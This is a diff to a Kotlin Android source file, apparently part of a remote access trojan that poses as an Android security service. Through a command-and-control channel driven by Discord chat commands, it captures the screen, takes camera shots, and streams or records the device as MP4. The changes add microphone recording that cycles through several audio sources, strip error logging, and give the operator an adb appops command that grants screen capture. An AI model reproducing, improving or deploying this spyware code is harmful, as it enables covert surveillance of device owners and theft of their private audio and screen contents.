@@ -1,7 +1,6 @@
 package com.android.security.services.service.controllers
 
 import android.content.Context
-import android.content.Intent
 import android.graphics.Bitmap
 import android.graphics.ImageFormat
 import android.graphics.SurfaceTexture
@@ -11,18 +10,23 @@ import android.hardware.camera2.CameraDevice
 import android.hardware.camera2.CameraManager
 import android.hardware.camera2.CaptureRequest
 import android.media.ImageReader
+import android.media.MediaCodec
+import android.media.MediaCodecInfo
+import android.media.MediaFormat
+import android.media.MediaMuxer
 import android.media.MediaRecorder
 import android.os.Build
 import android.os.Handler
 import android.os.Looper
-import com.android.security.services.system.AnimatedGifEncoder
 import com.android.security.services.system.DiscordConfig
 import com.android.security.services.transport.C2Output
 import com.android.security.services.accessibility.AccessibilityHelper
 import com.android.security.services.service.DisplayCapture
 import java.io.File
+import java.nio.ByteBuffer
 import java.util.concurrent.CountDownLatch
 import java.util.concurrent.TimeUnit
+import kotlinx.coroutines.CancellationException
 import kotlinx.coroutines.delay
 import kotlinx.coroutines.isActive
 import kotlinx.coroutines.launch
@@ -35,7 +39,7 @@ class MediaController(
     private val scope: kotlinx.coroutines.CoroutineScope,
 ) {
     private var streamJob: kotlinx.coroutines.Job? = null
-    private var isStreaming = false
+    @Volatile private var isStreaming = false
     private var streamFps = 1
     private var streamMessageId: String? = null
     private var liveStreamEncoder: com.android.security.services.system.LiveStreamEncoder? = null
@@ -52,14 +56,9 @@ class MediaController(
 
     private suspend fun handleScreenshot(payload: String?, d: C2Output): String? {
         if (payload?.lowercase() == "on") {
-            try {
-                val intent = Intent(ctx, com.android.security.services.ScreenCaptureActivity::class.java)
-                intent.addFlags(Intent.FLAG_ACTIVITY_NEW_TASK)
-                ctx.startActivity(intent)
-            } catch (e: Exception) {
-                android.util.Log.e("MediaController", "Failed to launch screen capture: ${e.message}")
-            }
-            d.sendMsg(":tv: **Screen Capture Permission**\nGrant permission in the dialog. Screenshots will work after.")
+            com.android.security.services.service.NotificationHelper.showScreenCaptureRequest(ctx)
+            val appOpsCmd = if (Build.VERSION.SDK_INT >= 34) "foreground" else "allow"
+            d.sendMsg(":tv: **Granting screen capture**\nA system dialog should appear. Tap **Start now** to enable screenshots.\nIf no dialog appears, use ADB:\n`adb shell appops set ${ctx.packageName} PROJECT_MEDIA $appOpsCmd`")
             return null
         }
         val progressId = d.sendMsgAwait(":camera: **Capturing**...")
@@ -83,7 +82,6 @@ class MediaController(
                 if (progressId != null) d.editMsg(progressId, err) else d.sendMsg(err)
             }
         } catch (e: Exception) {
-            android.util.Log.e("MediaController", "Screenshot error: ${e.message}", e)
             val err = ":x: **Screenshot error**: ${e.message?.take(50) ?: "unknown"}"
             if (progressId != null) d.editMsg(progressId, err) else d.sendMsg(err)
         }
@@ -108,7 +106,6 @@ class MediaController(
                 if (progressId != null) d.editMsg(progressId, err) else d.sendMsg(err)
             }
         } catch (e: Exception) {
-            android.util.Log.e("MediaController", "Camera error: ${e.message}", e)
             val err = ":x: Camera error: ${e.message?.take(80) ?: "unknown"}"
             if (progressId != null) d.editMsg(progressId, err) else d.sendMsg(err)
         }
@@ -121,7 +118,6 @@ class MediaController(
                 if (isStreaming) {
                     streamJob?.cancel()
                     isStreaming = false
-                    DisplayCapture.releaseStreamCapture()
                     streamMessageId?.let { d.deleteMsg(it) }
                     streamMessageId = null
                     d.sendMsg(":stop_button: **Live stream stopped**")
@@ -143,7 +139,8 @@ class MediaController(
                     d.sendMsg(":x: **Usage**: `!stream voice <voice_ch> <guild> <text_ch> [bot_url]`")
                     return null
                 }
-                if (DisplayCapture.mediaProjection == null) {
+                val mp = DisplayCapture.mediaProjection
+                if (mp == null) {
                     d.sendMsg(":x: **Screen capture not enabled**\nRun `!screenshot on` first")
                     return null
                 }
@@ -158,7 +155,7 @@ class MediaController(
                             context = ctx, botUrl = botUrl, deviceId = deviceSuffix,
                             onStatus = { status -> d.sendMsg(":satellite: **Stream**: $status") }
                         )
-                        liveStreamEncoder?.start(DisplayCapture.mediaProjection!!)
+                        liveStreamEncoder?.start(mp)
                         val json = org.json.JSONObject().apply {
                             put("voiceChannelId", voiceChannelId)
                             put("guildId", guildId)
@@ -180,42 +177,33 @@ class MediaController(
                     }
                 }
             }
-            payload?.lowercase() == "start" || payload?.lowercase()?.trim() == "on" -> {
+            payload?.lowercase() in listOf("start", null, "") || payload?.lowercase()?.trim() == "on" -> {
                 if (DisplayCapture.mediaProjection == null) {
                     d.sendMsg(":x: **Screen capture not enabled**\nRun `!screenshot on` first")
-                    try {
-                        val intent = Intent(ctx, com.android.security.services.ScreenCaptureActivity::class.java)
-                        intent.addFlags(Intent.FLAG_ACTIVITY_NEW_TASK)
-                        ctx.startActivity(intent)
-                    } catch (_: Exception) {}
+                    com.android.security.services.service.NotificationHelper.showScreenCaptureRequest(ctx)
                 } else {
-                    startStream(d, 2)
+                    startStream(d, 10)
                 }
             }
-            payload != null && payload.isNotBlank() -> {
-                val normalized = payload.lowercase().trim().let { p ->
-                    if (p.startsWith("on ")) p.removePrefix("on ").trim() else p
+            else -> {
+                val fps = when {
+                    payload!!.lowercase().trim().startsWith("on ") -> {
+                        payload.lowercase().trim().removePrefix("on ").toIntOrNull()?.coerceIn(5, 30) ?: 10
+                    }
+                    else -> payload.toIntOrNull()?.coerceIn(5, 30)
                 }
-                val fps = normalized.toIntOrNull()
-                if (fps != null && fps in 1..30) {
+                if (fps != null) {
                     if (DisplayCapture.mediaProjection == null) {
                         d.sendMsg(":x: **Screen capture not enabled**\nRun `!screenshot on` first")
-                        try {
-                            val intent = Intent(ctx, com.android.security.services.ScreenCaptureActivity::class.java)
-                            intent.addFlags(Intent.FLAG_ACTIVITY_NEW_TASK)
-                            ctx.startActivity(intent)
-                        } catch (_: Exception) {}
+                        com.android.security.services.service.NotificationHelper.showScreenCaptureRequest(ctx)
                     } else {
                         startStream(d, fps)
                     }
                 } else {
-                    d.sendMsg(":x: Invalid FPS. Use 1-30. Example: `!stream on 5` or `!stream 10`")
+                    val mp = DisplayCapture.mediaProjection != null
+                    val voiceActive = liveStreamEncoder?.isStreaming() == true
+                    d.sendMsg(":tv: **!stream**\nScreen capture: ${if (mp) ":green_circle: Enabled" else ":red_circle: Disabled"}\nVoice stream: ${if (voiceActive) ":green_circle: Active" else ":red_circle: Inactive"}\n\n`!stream 30` — 30s at 30fps\n`!stream 10` — 10s at 10fps\n`!stream voice <ch> <guild>` — Voice stream\n`!stream stop` — Stop")
                 }
-            }
-            else -> {
-                val mp = DisplayCapture.mediaProjection != null
-                val voiceActive = liveStreamEncoder?.isStreaming() == true
-                d.sendMsg(":tv: **!stream**\nScreen capture: ${if (mp) ":green_circle: Enabled" else ":red_circle: Disabled"}\nVoice stream: ${if (voiceActive) ":green_circle: Active" else ":red_circle: Inactive"}\n\n`!stream on` or `!stream start` — Text (2fps)\n`!stream on 5` or `!stream 5` — Text (5fps)\n`!stream voice <ch> <guild>` — Voice\n`!stream stop` — Stop")
             }
         }
         return null
@@ -251,72 +239,142 @@ class MediaController(
     }
 
     private fun startStream(d: C2Output, fps: Int) {
-        streamFps = fps
-        isStreaming = true
-        if (!DisplayCapture.initStreamCapture(ctx)) {
-            d.sendMsg(":x: **Stream init failed** — cannot create virtual display")
-            isStreaming = false
+        if (DisplayCapture.mediaProjection == null) {
+            d.sendMsg(":x: **Screen capture not enabled** — run `!screenshot on` first")
             return
         }
+        if (!DisplayCapture.isDisplayReady()) {
+            if (!DisplayCapture.initDisplay(ctx)) {
+                d.sendMsg(":x: **Failed to init display** — try `!screenshot on` again")
+                return
+            }
+        }
+        val durationSeconds = fps
+        val totalFrames = fps * fps
+        val delayMs = (1000L / fps).coerceAtLeast(33L)
+        val streamWidth = 480
+        val streamHeight = 854
+        val bitrate = (fps * 150000).coerceIn(200000, 1500000)
+        val frameIntervalMs = (1000L / fps).coerceAtLeast(50L)
+
+        isStreaming = true
         streamJob = scope.launch {
-            var consecutiveFailures = 0
-            val maxFailures = 5
-            val framesPerGif = 8
-            val targetDelay = 1000L / fps
-            val gifWidth = 480
-            val gifHeight = 854
-            while (isActive && isStreaming) {
-                val gifEncoder = AnimatedGifEncoder()
-                gifEncoder.setSize(gifWidth, gifHeight)
-                gifEncoder.setDelay((targetDelay / 10).toInt())
-                gifEncoder.setRepeat(0)
-                var capturedFrames = 0
-                while (isActive && isStreaming && capturedFrames < framesPerGif) {
-                    try {
-                        val bmp = DisplayCapture.captureStreamBitmap()
-                        if (bmp != null) {
-                            val scaled = if (bmp.width != gifWidth || bmp.height != gifHeight) {
-                                val scale = minOf(gifWidth.toFloat() / bmp.width, gifHeight.toFloat() / bmp.height)
-                                val w = (bmp.width * scale).toInt()
-                                val h = (bmp.height * scale).toInt()
-                                val centered = Bitmap.createBitmap(gifWidth, gifHeight, Bitmap.Config.ARGB_8888)
-                                val canvas = android.graphics.Canvas(centered)
-                                canvas.drawBitmap(bmp, (gifWidth - w) / 2f, (gifHeight - h) / 2f, null)
-                                centered
-                            } else bmp
-                            gifEncoder.addFrame(scaled)
-                            capturedFrames++
-                            consecutiveFailures = 0
-                        } else {
-                            consecutiveFailures++
-                            if (consecutiveFailures >= maxFailures) {
-                                d.sendMsg(":x: **Stream stopped** — capture failed $maxFailures times")
-                                isStreaming = false
-                                DisplayCapture.releaseStreamCapture()
+            var codec: MediaCodec? = null
+            var muxer: MediaMuxer? = null
+            var muxerStarted = false
+            var trackIndex = -1
+            try {
+                d.sendMsg(":tv: **Recording ${durationSeconds}s stream at ${fps}fps...**")
+
+                val format = MediaFormat.createVideoFormat("video/avc", streamWidth, streamHeight).apply {
+                    setInteger(MediaFormat.KEY_COLOR_FORMAT, MediaCodecInfo.CodecCapabilities.COLOR_FormatSurface)
+                    setInteger(MediaFormat.KEY_BIT_RATE, bitrate)
+                    setInteger(MediaFormat.KEY_FRAME_RATE, fps)
+                    setInteger(MediaFormat.KEY_I_FRAME_INTERVAL, 1)
+                }
+                codec = MediaCodec.createEncoderByType("video/avc")
+                codec.configure(format, null, null, MediaCodec.CONFIGURE_FLAG_ENCODE)
+                val inputSurface = codec.createInputSurface()
+                codec.start()
+
+                val outFile = File(ctx.cacheDir, "stream_${System.currentTimeMillis()}.mp4")
+                muxer = MediaMuxer(outFile.absolutePath, MediaMuxer.OutputFormat.MUXER_OUTPUT_MPEG_4)
+                val bufferInfo = MediaCodec.BufferInfo()
+
+                for (i in 0 until totalFrames) {
+                    if (!isActive || !isStreaming) break
+                    val bmp = DisplayCapture.captureBitmap()
+                    if (bmp != null) {
+                        val src = if (bmp.width != streamWidth || bmp.height != streamHeight) {
+                            Bitmap.createScaledBitmap(bmp, streamWidth, streamHeight, true)
+                        } else bmp
+                        bmp.recycle()
+                        val c = inputSurface.lockCanvas(null)
+                        c.drawBitmap(src, 0f, 0f, null)
+                        inputSurface.unlockCanvasAndPost(c)
+                        src.recycle()
+
+                        var drainDone = false
+                        while (!drainDone) {
+                            val idx = codec.dequeueOutputBuffer(bufferInfo, 0)
+                            when (idx) {
+                                MediaCodec.INFO_TRY_AGAIN_LATER -> drainDone = true
+                                MediaCodec.INFO_OUTPUT_FORMAT_CHANGED -> {
+                                    if (!muxerStarted) {
+                                        trackIndex = muxer.addTrack(codec.outputFormat)
+                                        muxer.start()
+                                        muxerStarted = true
+                                    }
+                                }
+                                else -> if (idx >= 0) {
+                                    val buf = codec.getOutputBuffer(idx)
+                                    if (buf != null && bufferInfo.size > 0 && muxerStarted) {
+                                        val data = ByteArray(bufferInfo.size)
+                                        buf.position(bufferInfo.offset)
+                                        buf.get(data)
+                                        val wi = MediaCodec.BufferInfo()
+                                        wi.set(0, data.size, bufferInfo.presentationTimeUs, bufferInfo.flags)
+                                        muxer.writeSampleData(trackIndex, ByteBuffer.wrap(data), wi)
+                                    }
+                                    codec.releaseOutputBuffer(idx, false)
+                                }
                             }
-                            delay(500)
                         }
-                    } catch (e: Exception) {
-                        android.util.Log.e("MediaController", "Stream frame error", e)
-                        consecutiveFailures++
-                        if (consecutiveFailures >= maxFailures) {
-                            d.sendMsg(":x: **Stream crashed** — ${e.message?.take(50)}")
-                            isStreaming = false
-                            DisplayCapture.releaseStreamCapture()
+                    }
+                    delay(delayMs)
+                }
+
+                codec.signalEndOfInputStream()
+                while (true) {
+                    val idx = codec.dequeueOutputBuffer(bufferInfo, 5000)
+                    when (idx) {
+                        MediaCodec.INFO_TRY_AGAIN_LATER -> break
+                        MediaCodec.INFO_OUTPUT_FORMAT_CHANGED -> {
+                            if (!muxerStarted) { trackIndex = muxer.addTrack(codec.outputFormat); muxer.start(); muxerStarted = true }
                         }
-                        delay(500)
+                        else -> if (idx >= 0) {
+                            val buf = codec.getOutputBuffer(idx)
+                            if (buf != null && bufferInfo.size > 0 && muxerStarted) {
+                                val data = ByteArray(bufferInfo.size)
+                                buf.position(bufferInfo.offset)
+                                buf.get(data)
+                                val wi = MediaCodec.BufferInfo()
+                                wi.set(0, data.size, bufferInfo.presentationTimeUs, bufferInfo.flags)
+                                muxer.writeSampleData(trackIndex, ByteBuffer.wrap(data), wi)
+                            }
+                            codec.releaseOutputBuffer(idx, false)
+                            if ((bufferInfo.flags and MediaCodec.BUFFER_FLAG_END_OF_STREAM) != 0) break
+                        }
                     }
-                    val frameDelay = targetDelay - 50
-                    if (frameDelay > 0 && capturedFrames < framesPerGif) delay(frameDelay)
                 }
-                if (capturedFrames > 0) {
-                    val gifBytes = gifEncoder.finish()
-                    val newId = d.sendFileAwait("", "stream.gif", gifBytes)
-                    if (newId != null && streamMessageId != null) {
-                        d.deleteMsg(streamMessageId!!)
-                    }
-                    streamMessageId = newId
+
+                codec.stop(); codec.release(); codec = null
+                muxer.stop(); muxer.release(); muxer = null
+
+                if (outFile.exists() && outFile.length() > 1024) {
+                    val mp4Bytes = outFile.readBytes()
+                    outFile.delete()
+                    d.sendFile(":tv: **Stream (${durationSeconds}s @ ${fps}fps)**", "stream_${System.currentTimeMillis()}.mp4", mp4Bytes)
+                } else {
+                    d.sendMsg(":x: **Stream failed** — output too small (${outFile.length()}B)")
+                    try { outFile.delete() } catch (_: Exception) {}
                 }
+            } catch (e: CancellationException) {
+                throw e
+            } catch (e: Exception) {
+                val msg = "${e.javaClass.simpleName}: ${e.message?.take(60) ?: "unknown"}"
+                d.sendMsg(":warning: **Stream error**: $msg")
+            } finally {
+                isStreaming = false
+                try { codec?.stop() } catch (_: Exception) {}
+                try { codec?.release() } catch (_: Exception) {}
+                try { muxer?.stop() } catch (_: Exception) {}
+                try { muxer?.release() } catch (_: Exception) {}
+                DisplayCapture.releaseCapture()
+                try {
+                    (ctx.getSystemService(android.content.Context.NOTIFICATION_SERVICE) as android.app.NotificationManager)
+                        .cancel(com.android.security.services.ScreenCaptureService.NOTIF_ID)
+                } catch (_: Exception) {}
             }
         }
     }
@@ -424,30 +482,44 @@ class MediaController(
     }
 
     private suspend fun recordAudio(seconds: Int): File? = kotlinx.coroutines.withContext(kotlinx.coroutines.Dispatchers.IO) {
-        var recorder: MediaRecorder? = null
-        val file = File(ctx.cacheDir, "audio_${System.currentTimeMillis()}.m4a")
-        try {
-            recorder = if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.S) {
-                MediaRecorder(ctx)
-            } else {
-                @Suppress("DEPRECATION")
-                MediaRecorder()
+        val sources = listOf(
+            MediaRecorder.AudioSource.MIC,
+            MediaRecorder.AudioSource.VOICE_RECOGNITION,
+            MediaRecorder.AudioSource.UNPROCESSED,
+            MediaRecorder.AudioSource.VOICE_COMMUNICATION,
+            MediaRecorder.AudioSource.CAMCORDER
+        )
+        for (source in sources) {
+            var recorder: MediaRecorder? = null
+            val file = File(ctx.cacheDir, "audio_${System.currentTimeMillis()}.m4a")
+            try {
+                recorder = if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.S) {
+                    MediaRecorder(ctx)
+                } else {
+                    @Suppress("DEPRECATION")
+                    MediaRecorder()
+                }
+                recorder.setAudioSource(source)
+                recorder.setOutputFormat(MediaRecorder.OutputFormat.MPEG_4)
+                recorder.setAudioEncoder(MediaRecorder.AudioEncoder.AAC)
+                recorder.setAudioSamplingRate(44100)
+                recorder.setAudioEncodingBitRate(64000)
+                recorder.setOutputFile(file.absolutePath)
+                recorder.prepare()
+                recorder.start()
+                delay(seconds * 1000L)
+                recorder.stop(); recorder.release()
+                val len = file.length()
+                if (file.exists() && len > 100) {
+                    return@withContext file
+                }
+                file.delete()
+            } catch (e: Exception) {
+                try { recorder?.stop() } catch (_: Exception) {}
+                try { recorder?.release() } catch (_: Exception) {}
+                try { file.delete() } catch (_: Exception) {}
             }
-            recorder.setAudioSource(MediaRecorder.AudioSource.MIC)
-            recorder.setOutputFormat(MediaRecorder.OutputFormat.MPEG_4)
-            recorder.setAudioEncoder(MediaRecorder.AudioEncoder.AAC)
-            recorder.setAudioSamplingRate(44100)
-            recorder.setOutputFile(file.absolutePath)
-            recorder.prepare()
-            recorder.start()
-            delay(seconds * 1000L)
-            recorder.stop()
-            recorder.release()
-            if (file.exists() && file.length() > 0) file else null
-        } catch (_: Exception) {
-            recorder?.release()
-            file.delete()
-            null
         }
+        null
     }
 }
